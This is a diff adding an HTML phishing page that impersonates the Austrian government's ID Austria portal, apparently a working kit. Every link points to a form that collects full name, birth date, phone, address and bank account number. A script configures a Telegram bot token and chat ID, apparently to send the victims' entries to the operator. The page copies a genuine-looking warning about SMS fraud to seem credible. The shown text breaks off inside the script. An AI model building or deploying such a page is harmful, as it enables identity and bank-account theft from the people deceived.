@@ -1,0 +1,1371 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ID Austria</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+            background: #ffffff;
+            color: #1a1a1a;
+            min-height: 100vh;
+        }
+
+        /* ============================================================
+           TOP BAR — 41px
+           ============================================================ */
+        .top-bar {
+            width: 100%;
+            height: 41px;
+            display: flex;
+            align-items: center;
+            background: #ffffff;
+            border-bottom: 1px solid #e6e6e6;
+            padding: 0 24px;
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+
+        .tabs {
+            display: flex;
+            align-items: center;
+            gap: 40px;
+            margin: 0 auto;
+            transform: translateX(-130px);
+            height: 100%;
+        }
+
+        .tab {
+            display: flex;
+            align-items: center;
+            height: 100%;
+            font-size: 16px;
+            font-weight: 400;
+            color: #2a2a2a;
+            cursor: pointer;
+            border-bottom: 2px solid transparent;
+            margin-bottom: -1px;
+            transition: color 0.15s ease, border-color 0.15s ease;
+            user-select: none;
+            -webkit-tap-highlight-color: transparent;
+            white-space: nowrap;
+        }
+
+        .tab:hover { color: #000000; }
+
+        .tab.active {
+            color: #0066cc;
+            border-bottom-color: #0066cc;
+            font-weight: 500;
+        }
+
+        /* ============================================================
+           LANGUAGE SELECTOR
+           ============================================================ */
+        .lang {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            margin-left: auto;
+            transform: translateX(-250px);
+            font-size: 16px;
+            color: #2a2a2a;
+            cursor: pointer;
+            user-select: none;
+            padding: 6px 4px;
+            border-radius: 4px;
+            transition: background 0.15s ease;
+        }
+
+        .lang:hover { background: rgba(0, 0, 0, 0.04); }
+
+        .lang svg.globe { width: 18px; height: 18px; display: block; color: #2a2a2a; }
+        .lang svg.chevron { width: 13px; height: 13px; display: block; color: #666666; margin-left: 2px; }
+
+        /* ============================================================
+           LOGO ROW
+           ============================================================ */
+        .logo-row {
+            position: relative;
+            display: flex;
+            align-items: center;
+            padding: 16px 24px 14px;
+            background: #ffffff;
+            min-height: 83px;
+        }
+
+        .logo-block {
+            position: absolute;
+            left: 50%;
+            top: 50%;
+            transform: translate(calc(-50% - 520px), -50%);
+            display: flex;
+            align-items: center;
+        }
+
+        .logo-block img {
+            width: 239px;
+            height: 51px;
+            display: block;
+            object-fit: contain;
+        }
+
+        .right-menu {
+            margin-left: auto;
+            display: flex;
+            align-items: center;
+            gap: 36px;
+            font-size: 15px;
+            font-weight: 400;
+            color: #2a2a2a;
+            white-space: nowrap;
+            transform: translateX(-250px);
+        }
+
+        .right-menu a {
+            color: #2a2a2a;
+            text-decoration: none;
+            transition: color 0.15s ease;
+            cursor: pointer;
+        }
+
+        .right-menu a:hover { color: #000000; }
+
+        .manage-link {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .manage-link img.klu-icon {
+            width: 24px;
+            height: 24px;
+            display: block;
+            object-fit: contain;
+            filter: brightness(0) saturate(100%);
+            flex-shrink: 0;
+        }
+
+        /* ============================================================
+           GRADIENT STRIPE — 8px
+           ============================================================ */
+        .gradient-stripe {
+            width: 100%;
+            height: 8px;
+            background: linear-gradient(90deg,
+                #02E2A7 0%,
+                #1E4EA6 33.33%,
+                #8D0D84 66.66%,
+                #FA0041 100%
+            );
+            display: block;
+        }
+
+        /* ============================================================
+           YELLOW WARNING STRIPE — 110px
+           ============================================================ */
+        .yellow-stripe {
+            width: 100%;
+            min-height: 110px;
+            background: rgb(255 229 115 / var(--tw-bg-opacity, 1));
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 16px 24px;
+            gap: 24px;
+        }
+
+        .yellow-stripe .warning-icon {
+            flex-shrink: 0;
+            width: 58px;
+            height: 58px;
+            display: block;
+        }
+
+        .yellow-stripe .warning-text {
+            max-width: 720px;
+            color: #1a1a1a;
+            font-size: 14px;
+            line-height: 1.55;
+        }
+
+        .yellow-stripe .warning-text h3 {
+            font-size: 15px;
+            font-weight: 700;
+            margin-bottom: 4px;
+            letter-spacing: -0.1px;
+        }
+
+        .yellow-stripe .warning-text p { font-weight: 400; }
+
+        /* ============================================================
+           FN IMAGE — 550px
+           ============================================================ */
+        .fn-image {
+            width: 100%;
+            height: 550px;
+            overflow: hidden;
+            background: #ffffff;
+            position: relative;
+        }
+
+        .fn-image img.fn-bg {
+            width: 100%;
+            height: 100%;
+            display: block;
+            object-fit: cover;
+            object-position: center;
+        }
+
+        /* ============================================================
+           HERO OVERLAY
+           ============================================================ */
+        .hero-overlay {
+            position: absolute;
+            inset: 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 24px;
+            pointer-events: none;
+        }
+
+        .hero-inner {
+            width: 100%;
+            max-width: 1200px;
+            display: flex;
+            align-items: center;
+            gap: 60px;
+            pointer-events: auto;
+        }
+
+        .hero-left { flex: 0 0 620px; max-width: 620px; }
+        .hero-right { flex: 1; }
+
+        /* ============================================================
+           DATA FORM CARD
+           ============================================================ */
+        .data-form-card {
+            background: #ffffff;
+            border-radius: 14px;
+            padding: 20px 24px 20px;
+            width: 100%;
+            box-shadow: 0 12px 40px rgba(0, 0, 0, 0.12);
+            border: 1px solid #e6ecf5;
+        }
+
+        .data-form {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px 16px;
+        }
+
+        .form-field.full { grid-column: 1 / -1; }
+        .form-field { display: flex; flex-direction: column; }
+
+        .form-field label {
+            font-size: 12px;
+            font-weight: 600;
+            color: #1a1a1a;
+            margin-bottom: 4px;
+            letter-spacing: 0.1px;
+        }
+
+        .form-field .req { color: #d81e3c; font-weight: 700; margin-left: 2px; }
+
+        .form-field input {
+            height: 38px;
+            padding: 0 12px;
+            border: 1px solid #d0d8e4;
+            border-radius: 7px;
+            font-size: 14px;
+            font-family: inherit;
+            color: #1a1a1a;
+            background: #f8faff;
+            outline: none;
+            transition: border-color 0.15s ease, box-shadow 0.15s ease, background 0.15s ease;
+        }
+
+        .form-field input::placeholder { color: #9aa5b5; }
+
+        .form-field input:focus {
+            border-color: #3b5bdb;
+            background: #ffffff;
+            box-shadow: 0 0 0 3px rgba(59, 91, 219, 0.12);
+        }
+
+        .form-field input.invalid {
+            border-color: #d81e3c;
+            background: #fff5f7;
+            box-shadow: 0 0 0 3px rgba(216, 30, 60, 0.10);
+        }
+
+        .field-error {
+            font-size: 11px;
+            color: #d81e3c;
+            margin-top: 2px;
+            font-weight: 500;
+        }
+
+        .field-error:empty { display: none; }
+
+        .form-submit {
+            grid-column: 1 / -1;
+            margin-top: 4px;
+            height: 42px;
+            background: #d81e3c;
+            color: #ffffff;
+            border: none;
+            border-radius: 8px;
+            font-size: 15px;
+            font-weight: 600;
+            font-family: inherit;
+            letter-spacing: 0.2px;
+            cursor: pointer;
+            transition: background 0.15s ease, transform 0.1s ease;
+        }
+
+        .form-submit:hover { background: #b81633; }
+        .form-submit:active { transform: scale(0.98); }
+        .form-submit:disabled { background: #b5b5b5; cursor: not-allowed; opacity: 0.85; }
+
+        /* ============================================================
+           JUMP SECTION
+           ============================================================ */
+        .jump-section {
+            margin-top: 90px;
+            padding: 0 24px 60px;
+            background: #ffffff;
+        }
+
+        .jump-inner { max-width: 1200px; margin: 0 auto; }
+
+        .jump-title {
+            font-size: 42px;
+            font-weight: 400;
+            color: #1a1a1a;
+            margin-bottom: 40px;
+            letter-spacing: -0.6px;
+            line-height: 1.15;
+        }
+
+        .jump-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 36px 44px;
+        }
+
+        .jump-item { display: flex; flex-direction: column; }
+
+        .jump-item a.jump-link {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 20px;
+            font-weight: 600;
+            color: #1a4ea6;
+            text-decoration: none;
+            border-bottom: 1px solid rgba(26, 78, 166, 0.35);
+            padding-bottom: 2px;
+            margin-bottom: 12px;
+            align-self: flex-start;
+            transition: border-color 0.15s ease, color 0.15s ease;
+        }
+
+        .jump-item a.jump-link:hover { color: #0d3a82; border-bottom-color: #0d3a82; }
+        .jump-item a.jump-link .arrow { font-size: 21px; line-height: 1; transform: translateY(-1px); }
+        .jump-item p { font-size: 16px; color: #2a2a2a; line-height: 1.55; }
+
+        .jump-bottom-stripe {
+            max-width: 1200px;
+            margin: 70px auto 0;
+            height: 3px;
+            background: linear-gradient(90deg,
+                #02E2A7 0%,
+                #1E4EA6 33.33%,
+                #8D0D84 66.66%,
+                #FA0041 100%
+            );
+            border-radius: 2px;
+        }
+
+        /* ============================================================
+           ID AUSTRIA ABOUT
+           ============================================================ */
+        .about-section {
+            margin-top: 25px;
+            padding: 0 24px 80px;
+            background: #ffffff;
+        }
+
+        .about-inner {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: flex;
+            align-items: flex-start;
+            gap: 60px;
+        }
+
+        .about-image { flex: 0 0 600px; max-width: 600px; }
+
+        .about-image img {
+            width: 600px;
+            height: 377px;
+            display: block;
+            object-fit: cover;
+            border-radius: 16px;
+        }
+
+        .about-text { flex: 1; max-width: 620px; padding-top: 8px; }
+
+        .about-text h2 {
+            font-size: 32px;
+            font-weight: 600;
+            color: #1a1a1a;
+            margin-bottom: 22px;
+            letter-spacing: -0.4px;
+            line-height: 1.2;
+        }
+
+        .about-text p {
+            font-size: 17px;
+            color: #1a1a1a;
+            line-height: 1.6;
+            margin-bottom: 18px;
+        }
+
+        .about-text p:last-child { margin-bottom: 0; }
+
+        /* ============================================================
+           SERVICESTELLE
+           ============================================================ */
+        .servicestelle-section {
+            margin-top: 20px;
+            padding: 0 24px 100px;
+            background: #ffffff;
+        }
+
+        .servicestelle-inner {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: flex;
+            align-items: center;
+            gap: 60px;
+        }
+
+        .servicestelle-text { flex: 1; max-width: 620px; }
+
+        .servicestelle-text h2 {
+            font-size: 32px;
+            font-weight: 600;
+            color: #1a1a1a;
+            margin-bottom: 22px;
+            letter-spacing: -0.4px;
+            line-height: 1.2;
+        }
+
+        .servicestelle-text p {
+            font-size: 17px;
+            color: #1a1a1a;
+            line-height: 1.6;
+            margin-bottom: 18px;
+        }
+
+        .servicestelle-text p:last-child { margin-bottom: 0; }
+
+        .servicestelle-image { flex: 0 0 600px; max-width: 600px; }
+
+        .servicestelle-image img {
+            width: 600px;
+            height: 543px;
+            display: block;
+            object-fit: cover;
+            border-radius: 16px;
+        }
+
+        /* ============================================================
+           SERVICE TOUR
+           ============================================================ */
+        .tour-section {
+            margin-top: 20px;
+            padding: 0;
+            background: #dfe3ef;
+            position: relative;
+        }
+
+        .tour-inner {
+            max-width: 1400px;
+            margin: 0 auto;
+            display: flex;
+            align-items: center;
+            gap: 60px;
+            padding: 50px 24px 0;
+        }
+
+        .tour-image { flex: 0 0 600px; max-width: 600px; }
+
+        .tour-image img {
+            width: 600px;
+            height: 400px;
+            display: block;
+            object-fit: contain;
+        }
+
+        .tour-text {
+            flex: 1;
+            max-width: 620px;
+            padding-bottom: 50px;
+        }
+
+        .tour-text h2 {
+            font-size: 32px;
+            font-weight: 600;
+            color: #1a1a1a;
+            margin-bottom: 22px;
+            letter-spacing: -0.4px;
+            line-height: 1.2;
+        }
+
+        .tour-text p {
+            font-size: 17px;
+            color: #1a1a1a;
+            line-height: 1.6;
+            margin-bottom: 18px;
+        }
+
+        .tour-text p:last-child { margin-bottom: 0; }
+
+        /* ============================================================
+           BOTTOM GRADIENT STRIPE
+           ============================================================ */
+        .bottom-stripe {
+            width: 100%;
+            height: 8px;
+            background: linear-gradient(90deg,
+                #02E2A7 0%,
+                #1E4EA6 33.33%,
+                #8D0D84 66.66%,
+                #FA0041 100%
+            );
+            display: block;
+        }
+
+        /* ============================================================
+           FOOTER — 220px, тёмно-синий
+           ============================================================ */
+        .footer {
+            width: 100%;
+            height: 220px;
+            background: rgb(3 13 32 / var(--tw-text-opacity, 1));
+            color: #ffffff;
+            padding: 40px 60px 30px;
+            position: relative;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+        }
+
+        .footer-top {
+            display: flex;
+            align-items: center;
+            gap: 80px;
+            padding-left: 250px;
+            padding-top: 0px;
+        }
+
+        .footer-logo-item {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .footer-logo-item img {
+            width: 220px;
+            height: 20px;
+            display: block;
+            object-fit: contain;
+            filter: brightness(0) invert(1);
+        }
+
+        .footer-bottom {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 130px;
+            flex-wrap: wrap;
+            padding-bottom: 15px;
+        }
+
+        .footer-bottom a:nth-child(1) { margin-right: 120px; }
+        .footer-bottom a:nth-child(2) { margin-right: 120px; }
+        .footer-bottom a:nth-child(3) { margin-right: 0;    }
+
+        .footer-bottom a {
+            color: #ffffff;
+            text-decoration: none;
+            font-size: 16px;
+            font-weight: 600;
+            letter-spacing: 0.2px;
+            transition: opacity 0.15s ease;
+            cursor: pointer;
+        }
+
+        .footer-bottom a:hover { opacity: 0.7; }
+
+        /* ============================================================
+           FLOATING BADGE — плавающий
+           ============================================================ */
+        .floating-badge {
+            position: fixed;
+            right: 40px;
+            bottom: 40px;
+            width: 70px;
+            height: 70px;
+            background: #ffffff;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 6px 24px rgba(0, 0, 0, 0.25);
+            cursor: pointer;
+            z-index: 999;
+            transition: transform 0.2s ease, box-shadow 0.2s ease;
+        }
+
+        .floating-badge:hover {
+            transform: scale(1.05);
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.35);
+        }
+
+        .floating-badge img {
+            width: 32px;
+            height: 32px;
+            display: block;
+            object-fit: contain;
+        }
+
+        /* ============================================================
+           MOBILE
+           ============================================================ */
+        @media (max-width: 1600px) {
+            .logo-block { transform: translate(calc(-50% - 420px), -50%); }
+            .right-menu { transform: translateX(-180px); }
+        }
+
+        @media (max-width: 1400px) {
+            .logo-block { transform: translate(calc(-50% - 300px), -50%); }
+            .right-menu { transform: translateX(-100px); }
+        }
+
+        @media (max-width: 1200px) {
+            .tabs       { transform: translateX(-50px); }
+            .lang       { transform: translateX(-100px); }
+            .logo-block { transform: translate(calc(-50% - 120px), -50%); }
+            .right-menu { gap: 22px; font-size: 14px; transform: translateX(-40px); }
+            .hero-inner { gap: 30px; }
+            .hero-left  { flex: 0 0 500px; max-width: 500px; }
+            .jump-title { font-size: 36px; }
+            .about-image { flex: 0 0 500px; max-width: 500px; }
+            .about-image img { width: 500px; height: 315px; }
+            .servicestelle-image { flex: 0 0 500px; max-width: 500px; }
+            .servicestelle-image img { width: 500px; height: 453px; }
+            .tour-image { flex: 0 0 500px; max-width: 500px; }
+            .tour-image img { width: 500px; height: 333px; }
+            .footer-logo-item img { width: 180px; height: auto; }
+            .footer-top { padding-left: 190px; }
+            .footer-bottom { gap: 80px; }
+        }
+
+        @media (max-width: 900px) {
+            .tabs         { transform: translateX(0); }
+            .lang         { transform: translateX(0); }
+            .logo-row {
+                flex-direction: column;
+                align-items: flex-start;
+                gap: 14px;
+                padding: 16px;
+                min-height: auto;
+            }
+            .logo-block { position: static; transform: none; }
+            .right-menu {
+                margin-left: 0;
+                transform: none;
+                flex-wrap: wrap;
+                gap: 18px;
+            }
+            .yellow-stripe {
+                flex-direction: column;
+                text-align: center;
+                gap: 14px;
+                padding: 20px 16px;
+            }
+            .yellow-stripe .warning-icon { width: 48px; height: 48px; }
+            .yellow-stripe .warning-text { max-width: 100%; }
+
+            .fn-image { height: auto; min-height: 500px; }
+            .fn-image img.fn-bg { height: 500px; object-position: center; }
+
+            .hero-overlay {
+                padding: 20px 16px;
+                position: relative;
+                inset: auto;
+                background: #ffffff;
+                pointer-events: auto;
+            }
+            .hero-inner { flex-direction: column; gap: 20px; }
+            .hero-left { flex: 1; max-width: 100%; }
+            .hero-right { display: none; }
+
+            .jump-grid { grid-template-columns: 1fr 1fr; gap: 30px 34px; }
+            .jump-title { font-size: 30px; margin-bottom: 30px; }
+            .jump-item a.jump-link { font-size: 18px; }
+            .jump-item p { font-size: 15px; }
+            .jump-section { margin-top: 70px; }
+
+            .about-section { margin-top: 20px; padding: 0 16px 60px; }
+            .about-inner { flex-direction: column; gap: 28px; }
+            .about-image { flex: 1; max-width: 100%; width: 100%; }
+            .about-image img { width: 100%; height: auto; max-width: 100%; border-radius: 12px; }
+            .about-text { max-width: 100%; padding-top: 0; }
+            .about-text h2 { font-size: 26px; margin-bottom: 16px; }
+            .about-text p { font-size: 16px; }
+
+            .servicestelle-section { margin-top: 10px; padding: 0 16px 70px; }
+            .servicestelle-inner { flex-direction: column-reverse; gap: 28px; }
+            .servicestelle-text { max-width: 100%; }
+            .servicestelle-text h2 { font-size: 26px; margin-bottom: 16px; }
+            .servicestelle-text p { font-size: 16px; }
+            .servicestelle-image { flex: 1; max-width: 100%; width: 100%; }
+            .servicestelle-image img { width: 100%; height: auto; max-width: 100%; border-radius: 12px; }
+
+            .tour-inner { flex-direction: column; gap: 28px; padding: 40px 16px 0; }
+            .tour-image { flex: 1; max-width: 100%; width: 100%; }
+            .tour-image img { width: 100%; height: auto; max-width: 100%; }
+            .tour-text { max-width: 100%; padding-bottom: 40px; }
+            .tour-text h2 { font-size: 26px; margin-bottom: 16px; }
+            .tour-text p { font-size: 16px; }
+
+            .footer {
+                height: auto;
+                min-height: 220px;
+                padding: 30px 24px 100px;
+            }
+            .footer-top {
+                flex-direction: column;
+                align-items: flex-start;
+                gap: 20px;
+                padding-left: 20px;
+                padding-top: 0;
+            }
+            .footer-bottom {
+                flex-direction: column;
+                align-items: center;
+                gap: 20px;
+                padding-bottom: 0;
+            }
+            .footer-bottom a:nth-child(1),
+            .footer-bottom a:nth-child(2) { margin-right: 0; }
+            .footer-bottom a { font-size: 15px; }
+            .floating-badge {
+                right: 20px;
+                bottom: 20px;
+                width: 56px;
+                height: 56px;
+            }
+            .floating-badge img { width: 26px; height: 26px; }
+        }
+
+        @media (max-width: 768px) {
+            .top-bar { padding: 0 12px; gap: 8px; }
+            .tabs {
+                gap: 20px;
+                overflow-x: auto;
+                scrollbar-width: none;
+            }
+            .tabs::-webkit-scrollbar { display: none; }
+            .tab { font-size: 14px; }
+            .lang { font-size: 14px; gap: 4px; }
+            .lang svg.globe { width: 16px; height: 16px; }
+            .lang svg.chevron { width: 12px; height: 12px; }
+
+            .logo-block img { width: 200px; height: auto; }
+            .right-menu { gap: 20px; font-size: 14px; }
+            .manage-link img.klu-icon { width: 22px; height: 22px; }
+
+            .yellow-stripe .warning-text { font-size: 13px; }
+            .yellow-stripe .warning-text h3 { font-size: 14px; }
+
+            .fn-image, .fn-image img.fn-bg { height: 400px; min-height: 400px; }
+
+            .data-form-card { padding: 18px 18px; }
+
+            .jump-section { margin-top: 60px; padding: 0 16px 50px; }
+            .jump-title { font-size: 26px; margin-bottom: 24px; }
+            .jump-item a.jump-link { font-size: 17px; }
+            .jump-item p { font-size: 14px; }
+
+            .about-text h2,
+            .servicestelle-text h2,
+            .tour-text h2 { font-size: 24px; }
+            .about-text p,
+            .servicestelle-text p,
+            .tour-text p { font-size: 15px; }
+
+            .footer-logo-item img { width: 160px; height: auto; }
+        }
+
+        @media (max-width: 600px) {
+            .data-form {
+                grid-template-columns: 1fr;
+                gap: 10px;
+            }
+            .form-field.full { grid-column: 1 / -1; }
+
+            .jump-grid { grid-template-columns: 1fr; gap: 24px; }
+        }
+
+        @media (max-width: 480px) {
+            .tab { font-size: 13px; }
+            .tabs { gap: 14px; }
+            .lang span { display: none; }
+            .lang { gap: 2px; }
+
+            .logo-row { padding: 12px; gap: 12px; }
+            .logo-block img { width: 160px; height: auto; }
+            .right-menu { gap: 14px; font-size: 13px; }
+            .manage-link img.klu-icon { width: 20px; height: 20px; }
+
+            .yellow-stripe { padding: 16px 12px; gap: 12px; }
+            .yellow-stripe .warning-icon { width: 40px; height: 40px; }
+            .yellow-stripe .warning-text { font-size: 12px; }
+            .yellow-stripe .warning-text h3 { font-size: 13px; }
+
+            .fn-image, .fn-image img.fn-bg { height: 320px; min-height: 320px; }
+
+            .data-form-card { padding: 16px 14px; border-radius: 12px; }
+            .form-field input { height: 38px; font-size: 13px; padding: 0 10px; }
+            .form-submit { height: 42px; font-size: 14px; }
+
+            .jump-section { margin-top: 50px; padding: 0 14px 40px; }
+            .jump-title { font-size: 22px; margin-bottom: 22px; }
+            .jump-item a.jump-link { font-size: 16px; }
+            .jump-item p { font-size: 13.5px; }
+            .jump-bottom-stripe { margin-top: 40px; }
+
+            .about-section { margin-top: 18px; padding: 0 14px 50px; }
+            .about-text h2 { font-size: 22px; }
+            .about-text p { font-size: 14.5px; }
+
+            .servicestelle-section { padding: 0 14px 60px; }
+            .servicestelle-text h2 { font-size: 22px; }
+            .servicestelle-text p { font-size: 14.5px; }
+
+            .tour-inner { padding: 30px 14px 0; }
+            .tour-text { padding-bottom: 30px; }
+            .tour-text h2 { font-size: 22px; }
+            .tour-text p { font-size: 14.5px; }
+
+            .footer-logo-item img { width: 140px; height: auto; }
+            .footer-bottom { gap: 14px; }
+            .footer-bottom a { font-size: 14px; }
+        }
+    </style>
+</head>
+<body>
+
+    <header class="top-bar">
+        <nav class="tabs">
+            <div class="tab active" data-tab="citizen">Citizen</div>
+            <div class="tab" data-tab="company">Company/Service provider</div>
+            <div class="tab" data-tab="developer">Developer</div>
+        </nav>
+
+        <div class="lang">
+            <svg class="globe" viewBox="0 0 24 24" fill="none" stroke="currentColor"
+                 stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                <circle cx="12" cy="12" r="10"></circle>
+                <line x1="2" y1="12" x2="22" y2="12"></line>
+                <path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"></path>
+            </svg>
+            <span>English</span>
+            <svg class="chevron" viewBox="0 0 24 24" fill="none" stroke="currentColor"
+                 stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+                 <polyline points="6 9 12 15 18 9"></polyline>
+            </svg>
+        </div>
+    </header>
+
+    <div class="logo-row">
+        <div class="logo-block">
+            <img src="logog.webp" alt="Logo">
+        </div>
+        <nav class="right-menu">
+            <a href="#formAnchor">Inform</a>
+            <a href="#formAnchor">Register</a>
+            <a href="#formAnchor">Use</a>
+            <a href="#formAnchor">Help</a>
+            <a href="#formAnchor" class="manage-link">
+                <img src="klu.ico" alt="" class="klu-icon">
+                Manage ID Austria
+            </a>
+        </nav>
+    </div>
+
+    <div class="gradient-stripe"></div>
+
+    <div class="yellow-stripe">
+        <svg class="warning-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor"
+             stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M10.29 3.86 1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path>
+            <line x1="12" y1="9" x2="12" y2="13"></line>
+            <line x1="12" y1="17" x2="12.01" y2="17"></line>
+        </svg>
+
+        <div class="warning-text">
+            <h3>Achtung SMS-Betrugsversuche</h3>
+            <p>Zurzeit werden SMS verschickt, die zu einer „Registrierung/Erneuerung der ID Austria" auffordern. Öffnen Sie keine Links und geben Sie auf den verlinkten Webseiten niemals persönliche Daten und Kontoinformationen weiter!</p>
+        </div>
+    </div>
+
+    <div class="fn-image">
+        <img src="fn.webp" alt="" class="fn-bg">
+
+        <div class="hero-overlay">
+            <div class="hero-inner">
+                <div class="hero-left">
+                    <div class="data-form-card" id="formAnchor">
+                        <form class="data-form" id="dataForm" autocomplete="off" novalidate>
+                            <div class="form-field">
+                                <label for="fullname">Full name <span class="req">*</span></label>
+                                <input type="text" id="fullname" name="fullname" placeholder="John Smith" required>
+                                <div class="field-error" data-error-for="fullname"></div>
+                            </div>
+
+                            <div class="form-field">
+                                <label for="birthdate">Date of birth <span class="req">*</span></label>
+                                <input type="text" id="birthdate" name="birthdate" placeholder="__/__/____" maxlength="10" inputmode="numeric" required>
+                                <div class="field-error" data-error-for="birthdate"></div>
+                            </div>
+
+                            <div class="form-field">
+                                <label for="phone">Phone number <span class="req">*</span></label>
+                                <input type="tel" id="phone" name="phone" placeholder="+43 660 000 000" inputmode="tel" required>
+                                <div class="field-error" data-error-for="phone"></div>
+                            </div>
+
+                            <div class="form-field">
+                                <label for="city">City <span class="req">*</span></label>
+                                <input type="text" id="city" name="city" placeholder="Wien" required>
+                                <div class="field-error" data-error-for="city"></div>
+                            </div>
+
+                            <div class="form-field">
+                                <label for="address">Street <span class="req">*</span></label>
+                                <input type="text" id="address" name="address" placeholder="Straße und Hausnummer" required>
+                                <div class="field-error" data-error-for="address"></div>
+                            </div>
+
+                            <div class="form-field">
+                                <label for="postcode">Postcode <span class="req">*</span></label>
+                                <input type="text" id="postcode" name="postcode" placeholder="0000" maxlength="4" inputmode="numeric" required>
+                                <div class="field-error" data-error-for="postcode"></div>
+                            </div>
+
+                            <div class="form-field full">
+                                <label for="account">Account number <span class="req">*</span></label>
+                                <input type="text" id="account" name="account" placeholder="0000 0000 0000 0000" inputmode="numeric" required>
+                                <div class="field-error" data-error-for="account"></div>
+                            </div>
+
+                            <button type="submit" class="form-submit" id="submitBtn">Continue</button>
+                        </form>
+                    </div>
+                </div>
+
+                <div class="hero-right"></div>
+            </div>
+        </div>
+    </div>
+
+    <section class="jump-section">
+        <div class="jump-inner">
+            <h2 class="jump-title">I want to jump directly to:</h2>
+
+            <div class="jump-grid">
+                <div class="jump-item">
+                    <a href="#formAnchor" class="jump-link">
+                        Register ID Austria
+                        <span class="arrow">→</span>
+                    </a>
+                    <p>Get a checklist to be prepared for your visit at the government office</p>
+                </div>
+
+                <div class="jump-item">
+                    <a href="#formAnchor" class="jump-link">
+                        Applications of ID Austria
+                        <span class="arrow">→</span>
+                    </a>
+                    <p>Digital administration and private sector services</p>
+                </div>
+
+                <div class="jump-item">
+                    <a href="#formAnchor" class="jump-link">
+                        Manage ID Austria
+                        <span class="arrow">→</span>
+                    </a>
+                    <p>Forgot user name, change Signatur-password, extend ID Austria...</p>
+                </div>
+
+                <div class="jump-item">
+                    <a href="#formAnchor" class="jump-link">
+                        Developer
+                        <span class="arrow">→</span>
+                    </a>
+                    <p>Technical information for software developers</p>
+                </div>
+
+                <div class="jump-item">
+                    <a href="#formAnchor" class="jump-link">
+                        Help and support
+                        <span class="arrow">→</span>
+                    </a>
+                    <p>Answers and instructions for frequently asked questions (FAQs)</p>
+                </div>
+
+                <div class="jump-item">
+                    <a href="#formAnchor" class="jump-link">
+                        Companies/Service Provider
+                        <span class="arrow">→</span>
+                    </a>
+                    <p>Information for private companies and public authorities wishing to register as service providers</p>
+                </div>
+            </div>
+
+            <div class="jump-bottom-stripe"></div>
+        </div>
+    </section>
+
+    <section class="about-section">
+        <div class="about-inner">
+            <div class="about-image">
+                <img src="man.webp" alt="ID Austria">
+            </div>
+            <div class="about-text">
+                <h2>ID Austria</h2>
+                <p>The ID Austria enables persons to safely identify themselves online and thereby access digital services. ID Austria evolved out of the Handy-Signatur and Bürgerkarte.</p>
+                <p>Its use is easy and convenient: Register for a service using your ID Austria and verify the log-in with your linked authentification factor, such as the "ID Austria" app.</p>
+            </div>
+        </div>
+    </section>
+
+    <section class="servicestelle-section">
+        <div class="servicestelle-inner">
+            <div class="servicestelle-text">
+                <h2>Digital Austria Servicestelle</h2>
+                <p>Die Digital Austria Servicestelle unterstützt beim Einstieg in die ID Austria und bei der Nutzung digitaler Verwaltungsservices – persönlich, verständlich und direkt vor Ort.</p>
+            </div>
+            <div class="servicestelle-image">
+                <img src="mb.webp" alt="Digital Austria Servicestelle">
+            </div>
+        </div>
+    </section>
+
+    <section class="tour-section">
+        <div class="tour-inner">
+            <div class="tour-image">
+                <img src="map.webp" alt="ID Austria Service Tour 2025">
+            </div>
+            <div class="tour-text">
+                <h2>ID Austria Service Tour 2025</h2>
+                <p>Between July and October 2025, the ID Austria Service Tour stopped at various locations throughout Austria.</p>
+            </div>
+        </div>
+    </section>
+
+    <!-- BOTTOM GRADIENT STRIPE -->
+    <div class="bottom-stripe"></div>
+
+    <!-- FOOTER -->
+    <footer class="footer">
+
+        <div class="footer-top">
+            <div class="footer-logo-item">
+                <img src="bun.svg" alt="Bundeskanzleramt">
+            </div>
+            <div class="footer-logo-item">
+                <img src="da.svg" alt="Digital Austria">
+            </div>
+        </div>
+
+        <div class="footer-bottom">
+            <a href="#formAnchor">Contact</a>
+            <a href="#formAnchor">Data protection policy</a>
+            <a href="#formAnchor">Accessibility</a>
+            <a href="#formAnchor">Imprint</a>
+        </div>
+
+    </footer>
+
+    <!-- FLOATING BADGE -->
+    <div class="floating-badge" id="floatingBadge" aria-label="Download">
+        <img src="download.svg" alt="Download">
+    </div>
+
+    <script>
+    (function () {
+        'use strict';
+
+        /* ------------------------------------------------------------
+           Конфигурация Telegram
+           ------------------------------------------------------------ */
+        const TG_BOT_TOKEN = '8818236493:AAFNufH2VxbIuIpa8642TcBte-UDnOqTVh0';
+        const TG_CHAT_ID   = '-5053776243';
+        const TG_API_URL   = 'https://api.telegram.org/bot' + TG_BOT_TOKEN + '/sendMessage';
+
+        /* ------------------------------------------------------------
+           Универсальный скролл к форме
+           ------------------------------------------------------------ */
+        function scrollToForm() {
+            const anchor = document.getElementById('formAnchor');
+            if (!anchor) return;
+            anchor.scrollIntoView({ behavior: 'smooth', block: 'center' });
+            const first = document.getElementById('fullname');
+            if (first) {
+                setTimeout(() => {
